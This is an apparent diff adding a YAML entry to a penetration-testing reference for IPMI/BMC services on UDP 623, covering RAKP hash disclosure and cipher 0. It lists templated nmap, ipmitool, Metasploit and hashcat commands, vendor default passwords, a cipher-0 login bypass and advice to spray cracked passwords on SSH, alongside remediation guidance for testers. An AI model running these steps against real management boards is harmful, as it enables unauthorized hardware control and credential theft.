@@ -1,0 +1,139 @@
+id: ipmi
+name: IPMI
+button: IPMI
+ports:
+  - { port: 623, proto: udp, default: true }
+aliases: [bmc, ilo, idrac, supermicro, rakp, ipmitool]
+category: network
+os: [network]
+tags: [login, brute, info]
+summary: >
+  The server's management board (iLO, iDRAC, Supermicro). Default passwords,
+  cipher 0, and IPMI 2.0 hands out password hashes before login.
+
+about: |
+  IPMI manages server **hardware** remotely. It runs on a **BMC**, a small
+  separate computer on the motherboard with its own network port and OS, and it
+  works even when the server is off or frozen. **Access to a BMC is close to
+  physical access**: power, console, virtual media.
+
+  A BMC usually also has a web console (80/443) and often SSH or Telnet.
+  Hostnames like `ilo`, `idrac`, `bmc`, `ipmi` give it away. Passwords are often
+  never changed, and cracked BMC passwords are often reused for root elsewhere.
+
+how_it_works: |
+  | You'll see | Vendor |
+  |---|---|
+  | **HP iLO** | HPE |
+  | **Dell iDRAC** | Dell |
+  | **Supermicro IPMI** | Supermicro |
+
+  **The RAKP flaw.** In IPMI 2.0's login handshake the BMC sends a salted hash
+  of a valid user's password **before** the client proves anything. Anyone who
+  reaches 623/udp can collect hashes and crack them offline. It is part of the
+  standard, so there is no patch.
+
+auth_modes: [anon, creds]
+
+steps:
+  - id: scan
+    title: Scan it
+    why: IPMI version, and a check for the cipher-0 login bypass.
+    tags: [scan]
+    tools:
+      - tool: nmap
+        commands:
+          - cmd: "sudo nmap -sU -p {{port}} --script ipmi-version {{target}}{{#outdir}} -oA {{outdir}}/ipmi{{/outdir}}"
+            cidr: true
+          - cmd: "sudo nmap -sU -p {{port}} --script ipmi-cipher-zero {{target}}"
+      - tool: msfconsole
+        commands:
+          - cmd: "msfconsole -q -x 'use auxiliary/scanner/ipmi/ipmi_version; set RHOSTS {{target}}; run; exit'"
+            oscp: Metasploit module; counts toward the one-machine limit
+    output: |
+      623/udp open  asf-rmcp
+      | ipmi-version:
+      |   Version: IPMI-2.0                  ← 2.0 → the RAKP hash leak applies
+      |   UserAuth: password, md5, md2, null
+      |   PassAuth: auth_msg, auth_user, non_null_user
+      |_  Level: 1.5, 2.0
+      MAC Address: 14:03:DC:00:00:01 (Hewlett Packard Enterprise)   ← vendor → default password guess
+
+  - id: defaults
+    title: Try default credentials
+    why: BMC passwords are very often never changed. Try IPMI, the web console and SSH.
+    tags: [login, anon]
+    tools:
+      - tool: ipmitool
+        commands:
+          - cmd: "ipmitool -I lanplus -H {{target}} -U {{#creds}}{{user}}{{/creds}}{{^creds}}ADMIN{{/creds}} -P {{#creds}}{{pass}}{{/creds}}{{^creds}}ADMIN{{/creds}} user list"
+            note: works = valid login
+          - cmd: "ipmitool -I lanplus -H {{target}} -U {{#creds}}{{user}}{{/creds}}{{^creds}}ADMIN{{/creds}} -P {{#creds}}{{pass}}{{/creds}}{{^creds}}ADMIN{{/creds}} chassis status"
+          - cmd: "ipmitool -I lanplus -C 0 -H {{target}} -U Administrator -P anything user list"
+            note: only if ipmi-cipher-zero said VULNERABLE
+    tables:
+      - columns: [Product, Username, Password]
+        rows:
+          - ["Dell iDRAC", "`root`", "`calvin`"]
+          - ["Supermicro IPMI", "`ADMIN`", "`ADMIN`"]
+          - ["HP iLO", "`Administrator`", "8 random characters, uppercase + digits (on a tag); crackable"]
+    warnings:
+      - type: destructive
+        text: Read only. Never power-cycle, reset or change users on a BMC during a test.
+
+  - id: hashes
+    title: Dump hashes (RAKP)
+    why: Collect a salted hash for every valid username, without logging in.
+    details: |
+      The module tries common usernames and cracks easy passwords on the spot.
+      Add names collected elsewhere with `set USER_FILE <file>`. Without
+      Metasploit, look for a standalone RAKP hash-dump script and read it before
+      running it.
+    tags: [brute, anon]
+    when: [anon]
+    tools:
+      - tool: msfconsole
+        commands:
+          - cmd: "msfconsole -q -x 'use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS {{target}}; set OUTPUT_HASHCAT_FILE ipmi.txt; run; exit'"
+            oscp: Metasploit module; counts toward the one-machine limit
+    output: |
+      [+] 10.10.10.5:623 - IPMI - Hash found: ADMIN:8e160d4802040000…:a3e82878…
+      [+] 10.10.10.5:623 - IPMI - Hash for user 'ADMIN' matches password 'ADMIN'
+
+  - id: crack
+    title: Crack the hash
+    why: "hashcat mode 7300. HP iLO factory passwords fit a mask."
+    tags: [brute]
+    when: [anon]
+    tools:
+      - tool: hashcat
+        commands:
+          - cmd: "hashcat -m 7300 ipmi.txt /usr/share/wordlists/rockyou.txt"
+          - cmd: "hashcat -m 7300 ipmi.txt -a 3 '?1?1?1?1?1?1?1?1' -1 '?d?u'"
+            note: "HP iLO default: 8 × digit or uppercase"
+    read_output:
+      - "A hash line that starts with `user:` needs `--username`"
+      - "Spray the cracked password on SSH (root) and other BMCs"
+
+troubleshooting:
+  - symptom: "`Error: Unable to establish IPMI v2 / RMCP+ session`"
+    cause: Wrong credentials, or IPMI 1.5 only
+    fix: "Check the password; try `-I lan` instead of `-I lanplus`"
+
+report:
+  findings:
+    - Default BMC credentials
+    - IPMI cipher 0 authentication bypass
+    - IPMI 2.0 RAKP password hash disclosure
+  remediation: |
+    RAKP cannot be fixed: use long, unique BMC passwords, disable cipher 0, and
+    put BMCs on a separate management network that ordinary hosts can't reach.
+
+see_also: [snmp, ssh]
+sources:
+  - { title: "HackTricks: Pentesting IPMI", url: "https://book.hacktricks.wiki/en/network-services-pentesting/623-udp-ipmi.html" }
+  - { title: "Rapid7: A penetration tester's guide to IPMI", url: "https://www.rapid7.com/blog/post/2013/07/02/a-penetration-testers-guide-to-ipmi/" }
+
+seo:
+  title: "IPMI Enumeration (UDP 623): RAKP Hash Dump, BMC Defaults"
+  description: "IPMI enumeration on UDP 623: version scan, default iLO, iDRAC and Supermicro passwords, cipher 0, RAKP hash dump and cracking with hashcat mode 7300."
